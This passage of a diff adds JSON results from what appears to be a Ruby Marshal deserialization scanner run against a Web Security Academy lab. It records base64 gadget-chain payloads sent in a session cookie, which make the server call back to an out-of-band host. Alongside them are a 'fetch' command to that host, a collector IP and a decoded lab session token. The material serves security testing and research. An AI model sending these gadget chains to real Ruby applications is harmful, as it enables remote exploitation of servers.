+          "payload": "BAhbB2MVR2VtOjpTcGVjRmV0Y2hlcnU6F0dlbTo6U3BlY2lmaWNhdGlvbgJdAgQIWxhJIgozLjYuNwY6BkVUaQkwMEl1OglUaW1lDUAAFMAAAAAABjoJem9uZUkiCFVUQwY7AEYwVToVR2VtOjpSZXF1aXJlbWVudFsGWwZbB0kiBz49BjsAVFU6EUdlbTo6VmVyc2lvblsGSSIGMAY7AEZVOwhbBlsGQAwwWwBJIgAGOwBUMFsAMDBUbzoeR2VtOjpSZXF1ZXN0U2V0OjpMb2NrZmlsZQc6CUBzZXRvOhRHZW06OlJlcXVlc3RTZXQGOhVAc29ydGVkX3JlcXVlc3RzWwZvOiZHZW06OlJlc29sdmVyOjpJbmRleFNwZWNpZmljYXRpb24HOgpAbmFtZUkiCW5hbWUGOwBUOgxAc291cmNlbzoQR2VtOjpTb3VyY2UHOglAdXJpbzoOVVJJOjpIVFRQCzoKQHBhdGhJIgYvBjsAVDoMQHNjaGVtZUkiB3MzBjsAVDoKQGhvc3RJIjFiNTgxNjJmNjlkODkub29iLmV0aGljcXVvY3RoZXNpcy5pZC52bi94LnJ6PwY7AFQ6CkBwb3J0SSJ2Ly4uLy4uLy4uLy4uLy4uLy4uLy4uLy4uLy4uLy4uLy4uLy4uLy4uLy4uLy4uL3RtcC9jYWNoZS9idW5kbGVyL2dpdC9hbnktYzVmZTAyMDBkMWM3YTUxMzliZDE4ZmQyMjI2OGM0Y2E4YmY0NWU5MC8GOwBUOgpAdXNlckkiCGFueQY7AFQ6DkBwYXNzd29yZEkiCGFueQY7AFQ6EkB1cGRhdGVfY2FjaGVUOhJAZGVwZW5kZW5jaWVzWwBbAHsA",
+          "payload_type": "ruby_marshal_oob",
+          "sent_value": "BAhbB2MVR2VtOjpTcGVjRmV0Y2hlcnU6F0dlbTo6U3BlY2lmaWNhdGlvbgJdAgQIWxhJIgozLjYuNwY6BkVUaQkwMEl1OglUaW1lDUAAFMAAAAAABjoJem9uZUkiCFVUQwY7AEYwVToVR2VtOjpSZXF1aXJlbWVudFsGWwZbB0kiBz49BjsAVFU6EUdlbTo6VmVyc2lvblsGSSIGMAY7AEZVOwhbBlsGQAwwWwBJIgAGOwBUMFsAMDBUbzoeR2VtOjpSZXF1ZXN0U2V0OjpMb2NrZmlsZQc6CUBzZXRvOhRHZW06OlJlcXVlc3RTZXQGOhVAc29ydGVkX3JlcXVlc3RzWwZvOiZHZW06OlJlc29sdmVyOjpJbmRleFNwZWNpZmljYXRpb24HOgpAbmFtZUkiCW5hbWUGOwBUOgxAc291cmNlbzoQR2VtOjpTb3VyY2UHOglAdXJpbzoOVVJJOjpIVFRQCzoKQHBhdGhJIgYvBjsAVDoMQHNjaGVtZUkiB3MzBjsAVDoKQGhvc3RJIjFiNTgxNjJmNjlkODkub29iLmV0aGljcXVvY3RoZXNpcy5pZC52bi94LnJ6PwY7AFQ6CkBwb3J0SSJ2Ly4uLy4uLy4uLy4uLy4uLy4uLy4uLy4uLy4uLy4uLy4uLy4uLy4uLy4uLy4uL3RtcC9jYWNoZS9idW5kbGVyL2dpdC9hbnktYzVmZTAyMDBkMWM3YTUxMzliZDE4ZmQyMjI2OGM0Y2E4YmY0NWU5MC8GOwBUOgpAdXNlckkiCGFueQY7AFQ6DkBwYXNzd29yZEkiCGFueQY7AFQ6EkB1cGRhdGVfY2FjaGVUOhJAZGVwZW5kZW5jaWVzWwBbAHsACg==",
+          "signal": "weak"
+        },
+        {
+          "baseline": {
+            "body_sample": "<!DOCTYPE html>\n<html>\n<!--LAB_HEAD_START-->\n    <head>\n        <link href=/resources/labheader/css/academyLabHeader.css rel=stylesheet>\n        <link href=/resources/css/labsEcommerce.css rel=stylesheet>\n        <title>Exploiting Ruby deserialization using a documented gadget chain</title>\n    </head>\n<!--LAB_HEAD_END-->\n    <body>\n        <script src=\"/resources/labheader/js/labHeader.js\"></script>\n        <!--LAB_HEADER_START-->\n        <div id=\"academyLabHeader\">\n            <section class='academyLabBanner'>\n                <div class=container>\n                    <div class=logo></div>\n                        <div class=title-container>\n                            <h2>Exploiting Ruby deserialization using a documented gadget chain</h2>\n                            <a class=link-back ",
+            "length": 3835,
+            "status": 200
+          },
+          "chain": "GitHubSecurityLab Marshal detection (3.4-rc)",
+          "command": "fetch b58162f69d89.oob.ethicquocthesis.id.vn/x.rz",
+          "function": null,
+          "indicators": [
+            "Status code changed: baseline=200 mutated=500",
+            "Error/exception disclosure in response: ['internal server error']",
+            "Control probe (non-serialized junk) returned the same status 500 and a near-identical body (similarity=0.81) with no deserializer-specific marker — the server reacts the same to any invalid value, so this change is NOT deserialization-specific (downgraded, verify manually)"
+          ],
+          "mutated": {
+            "body_sample": "<!DOCTYPE html>\n<html>\n<!--LAB_HEAD_START-->\n    <head>\n        <link href=/resources/labheader/css/academyLabHeader.css rel=stylesheet>\n        <link href=/resources/css/labs.css rel=stylesheet>\n        <title>Exploiting Ruby deserialization using a documented gadget chain</title>\n    </head>\n<!--LAB_HEAD_END-->\n        <script src=\"/resources/labheader/js/labHeader.js\"></script>\n        <!--LAB_HEADER_START-->\n        <div id=\"academyLabHeader\">\n            <section class='academyLabBanner'>\n                <div class=container>\n                    <div class=logo></div>\n                        <div class=title-container>\n                            <h2>Exploiting Ruby deserialization using a documented gadget chain</h2>\n                            <a id='lab-link' class='button' href='/",
+            "length": 3654,
+            "status": 500
+          },
+          "oob_canary": true,
+          "oob_kind": "lookup",
+          "payload": "BAhbB2MVR2VtOjpTcGVjRmV0Y2hlclU6EUdlbTo6VmVyc2lvblsGbzoeR2VtOjpSZXF1ZXN0U2V0OjpMb2NrZmlsZQo6CUBzZXRvOhRHZW06OlJlcXVlc3RTZXQGOhVAc29ydGVkX3JlcXVlc3RzWwZvOiZHZW06OlJlc29sdmVyOjpJbmRleFNwZWNpZmljYXRpb24HOgpAbmFtZUkiCW5hbWUGOgZFVDoMQHNvdXJjZW86EEdlbTo6U291cmNlBzoJQHVyaW86DlVSSTo6SFRUUAs6CkBwYXRoSSIGLwY7DFQ6DEBzY2hlbWVJIgdzMwY7DFQ6CkBob3N0SSIxYjU4MTYyZjY5ZDg5Lm9vYi5ldGhpY3F1b2N0aGVzaXMuaWQudm4veC5yej8GOwxUOgpAcG9ydEkidi8uLi8uLi8uLi8uLi8uLi8uLi8uLi8uLi8uLi8uLi8uLi8uLi8uLi8uLi8uLi90bXAvY2FjaGUvYnVuZGxlci9naXQvYW55LWM1ZmUwMjAwZDFjN2E1MTM5YmQxOGZkMjIyNjhjNGNhOGJmNDVlOTAvBjsMVDoKQHVzZXJJIghhbnkGOwxUOg5AcGFzc3dvcmRJIghhbnkGOwxUOhJAdXBkYXRlX2NhY2hlVDoSQGRlcGVuZGVuY2llc1sAOhNAZ2VtX2RlcHNfZmlsZUkiBi8GOwxUOhJAZ2VtX2RlcHNfZGlySSIGLwY7DFQ6D0BwbGF0Zm9ybXNbAA==",
+          "payload_type": "ruby_marshal_oob",
+          "sent_value": "BAhbB2MVR2VtOjpTcGVjRmV0Y2hlclU6EUdlbTo6VmVyc2lvblsGbzoeR2VtOjpSZXF1ZXN0U2V0OjpMb2NrZmlsZQo6CUBzZXRvOhRHZW06OlJlcXVlc3RTZXQGOhVAc29ydGVkX3JlcXVlc3RzWwZvOiZHZW06OlJlc29sdmVyOjpJbmRleFNwZWNpZmljYXRpb24HOgpAbmFtZUkiCW5hbWUGOgZFVDoMQHNvdXJjZW86EEdlbTo6U291cmNlBzoJQHVyaW86DlVSSTo6SFRUUAs6CkBwYXRoSSIGLwY7DFQ6DEBzY2hlbWVJIgdzMwY7DFQ6CkBob3N0SSIxYjU4MTYyZjY5ZDg5Lm9vYi5ldGhpY3F1b2N0aGVzaXMuaWQudm4veC5yej8GOwxUOgpAcG9ydEkidi8uLi8uLi8uLi8uLi8uLi8uLi8uLi8uLi8uLi8uLi8uLi8uLi8uLi8uLi8uLi90bXAvY2FjaGUvYnVuZGxlci9naXQvYW55LWM1ZmUwMjAwZDFjN2E1MTM5YmQxOGZkMjIyNjhjNGNhOGJmNDVlOTAvBjsMVDoKQHVzZXJJIghhbnkGOwxUOg5AcGFzc3dvcmRJIghhbnkGOwxUOhJAdXBkYXRlX2NhY2hlVDoSQGRlcGVuZGVuY2llc1sAOhNAZ2VtX2RlcHNfZmlsZUkiBi8GOwxUOhJAZ2VtX2RlcHNfZGlySSIGLwY7DFQ6D0BwbGF0Zm9ybXNbAAo=",
+          "signal": "weak"
+        }
+      ],
+      "confidence": "Medium",
+      "evidence": "dynamic-weak",
+      "exploit_type": "Ruby Marshal Deserialization",
+      "indicators": [
+        "Status code changed: baseline=200 mutated=500",
+        "Error/exception disclosure in response: ['internal server error']",
+        "Control probe (non-serialized junk) returned the same status 500 and a near-identical body (similarity=0.96) with no deserializer-specific marker — the server reacts the same to any invalid value, so this change is NOT deserialization-specific (downgraded, verify manually)"
+      ],
+      "location": "cookie",
+      "method": "GET",
+      "mutations_count": 3,
+      "name": "session",
+      "normalized": [
+        "\u0004\bo:\tUser\u0007:\u000e@usernameI\"\u000bwiener\u0006:\u0006EF:\u0012@access_tokenI\"%ef8wqx5vzk1o8vfbxe8by1me6uy8an8x\u0006;\u0007F"
+      ],
+      "notes": "Ruby Marshal stream detected by Fingerprint stage (suspected) | Mutation sends a benign Marshal object (in-band marker) plus, when an OOB domain is set, the GitHubSecurityLab detection gadget chains (OOB callback, observed to fire on Ruby 3.2.x-3.3.x; not on 2.7-3.1 or 3.4.x)",
+      "occurrences": 1,
+      "oob_attempts": [
+        1,
+        2
+      ],
+      "oob_token": "b58162f69d89",
+      "severity": "High",
+      "severity_note": null,
+      "subtype": null,
+      "suggested_probe": "ruby_marshal",
+      "type": "Ruby",
+      "url": "https://0a00001604f162fb811f6b94001f0096.web-security-academy.net/product?productId=1"
+    }
+  ],
+  "stats": {
+    "after_filter": 5,
+    "duration_seconds": 61.1,
+    "dynamic_strong": 0,
+    "findings": 5,
+    "finished_at": "2026-12-11T20:56:12+07:00",
+    "oob": {
+      "base_domain": "oob.ethicquocthesis.id.vn",
+      "collector": "http://157.245.194.153",
+      "confirmed": 0,
+      "status": "ran",
+      "tokens_polled": 5
+    },
+    "started_at": "2026-12-11T20:55:10+07:00",
+    "vectors_scanned": 181
+  },
+  "target": "0a00001604f162fb811f6b94001f0096.web-security-academy.net"
+}
